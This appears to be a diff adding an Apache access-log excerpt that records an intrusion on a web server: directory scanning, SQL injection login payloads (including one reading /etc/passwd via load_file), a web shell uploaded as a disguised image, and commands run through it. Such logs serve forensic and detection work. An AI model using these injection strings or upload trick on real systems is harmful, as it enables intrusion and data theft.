@@ -1,0 +1,16 @@
+# host: web01 (10.0.20.11) — /var/log/apache2/access.log (excerpt, 2026-11-03)
+10.0.20.60 - - [03/Nov/2026:08:15:04 +0000] "GET /index.php HTTP/1.1" 200 4823 "-" "Mozilla/5.0 (Windows NT 10.0)"
+203.0.113.45 - - [03/Nov/2026:09:20:11 +0000] "GET /admin HTTP/1.1" 404 491 "-" "gobuster/3.6"
+203.0.113.45 - - [03/Nov/2026:09:20:11 +0000] "GET /backup HTTP/1.1" 404 491 "-" "gobuster/3.6"
+203.0.113.45 - - [03/Nov/2026:09:20:12 +0000] "GET /uploads HTTP/1.1" 200 712 "-" "gobuster/3.6"
+203.0.113.45 - - [03/Nov/2026:09:20:12 +0000] "GET /login.php HTTP/1.1" 200 1544 "-" "gobuster/3.6"
+203.0.113.45 - - [03/Nov/2026:09:22:33 +0000] "POST /login.php HTTP/1.1" 200 1544 "-" "python-requests/2.31"
+203.0.113.45 - - [03/Nov/2026:09:22:34 +0000] "POST /login.php HTTP/1.1" 500 622 "-" "python-requests/2.31"
+# body of the 09:22:34 request contained:  user=admin' OR '1'='1'-- -&pass=x
+203.0.113.45 - - [03/Nov/2026:09:23:01 +0000] "POST /login.php HTTP/1.1" 200 1544 "-" "python-requests/2.31"
+# body:  user=admin' UNION SELECT 1,2,load_file('/etc/passwd')-- -&pass=x
+203.0.113.45 - - [03/Nov/2026:09:31:48 +0000] "POST /uploads/upload.php HTTP/1.1" 200 88 "-" "python-requests/2.31"
+# multipart upload of a file named "logo.php.jpg" containing a PHP web shell
+203.0.113.45 - - [03/Nov/2026:09:32:10 +0000] "GET /uploads/logo.php.jpg?cmd=id HTTP/1.1" 200 54 "-" "curl/8.5.0"
+203.0.113.45 - - [03/Nov/2026:09:32:41 +0000] "GET /uploads/logo.php.jpg?cmd=whoami HTTP/1.1" 200 37 "-" "curl/8.5.0"
+10.0.20.60 - - [03/Nov/2026:11:02:19 +0000] "GET /products.php?id=14 HTTP/1.1" 200 6610 "-" "Mozilla/5.0 (Windows NT 10.0)"
